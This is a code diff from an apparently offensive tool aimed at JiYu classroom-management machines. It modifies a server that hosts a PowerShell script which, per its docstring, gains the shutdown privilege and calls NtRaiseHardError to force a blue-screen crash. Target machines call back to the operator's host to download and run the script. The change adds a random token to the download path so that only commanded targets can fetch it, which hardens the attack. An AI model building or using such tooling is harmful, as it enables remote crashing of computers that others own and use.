@@ -9,11 +9,11 @@
 关机特权并调用 NtRaiseHardError。
 """
 
+import secrets
 from threading import Lock
 
 from NeoJiYuTrainer.Packets.Codec import pkg_sendlist
 from NeoJiYuTrainer.Packets.Constants import (
-    BLUE_SCREEN_PATH,
     BLUE_SCREEN_SCRIPT,
     BLUE_SCREEN_SERVE_SECONDS,
     BLUE_SCREEN_WAIT_SECONDS,
@@ -36,9 +36,9 @@ class BlueScreenServer(ScriptHttpServer):
         Args:
             host: 目标回连用的本机 IPv4 地址，监听端口由系统分配。
         """
-        super().__init__(
-            host, BLUE_SCREEN_SCRIPT, BLUE_SCREEN_PATH, BLUE_SCREEN_SERVE_SECONDS
-        )
+        # 路径里带随机令牌，局域网内只有拿到命令的目标才能下载脚本。
+        path = "/bs-%s.ps1" % secrets.token_urlsafe(8)
+        super().__init__(host, BLUE_SCREEN_SCRIPT, path, BLUE_SCREEN_SERVE_SECONDS)
 
     @property
     def url(self):
